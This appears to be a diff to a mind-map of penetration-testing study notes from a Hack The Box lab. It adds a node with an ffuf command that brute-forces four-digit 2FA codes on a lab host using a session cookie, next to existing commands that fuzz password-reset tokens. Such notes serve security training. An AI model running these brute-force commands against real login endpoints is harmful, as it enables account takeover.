@@ -1588,6 +1588,9 @@
 <node TEXT="seq -w 0 9999 &gt; tokens.txt" ID="ID_17730723" CREATED="1798598192126" MODIFIED="1798598194005"/>
 <node TEXT="ffuf -w ./tokens.txt -u http://weak_reset.htb/reset_password.php?token=FUZZ -fr &quot;The provided token is invalid&quot;" ID="ID_246813830" CREATED="1798598206116" MODIFIED="1798598206925"/>
 </node>
+<node TEXT="Brute-Forcing 2FA Codes" ID="ID_1557423220" CREATED="1798605339145" MODIFIED="1798605340571">
+<node TEXT="starkiller9000000@htb[/htb]$ ffuf -w ./tokens.txt -u http://bf_2fa.htb/2fa.php -X POST -H &quot;Content-Type: application/x-www-form-urlencoded&quot; -b &quot;PHPSESSID=fpfcm5b8dh1ibfa7idg0he7l93&quot; -d &quot;otp=FUZZ&quot; -fr &quot;Invalid 2FA Code&quot;" ID="ID_625249280" CREATED="1798616243426" MODIFIED="1798616244810"/>
+</node>
 <node TEXT="Vulnerable Password Reset" ID="ID_1567849184" CREATED="1798619227809" MODIFIED="1798619229496"/>
 </node>
 </node>
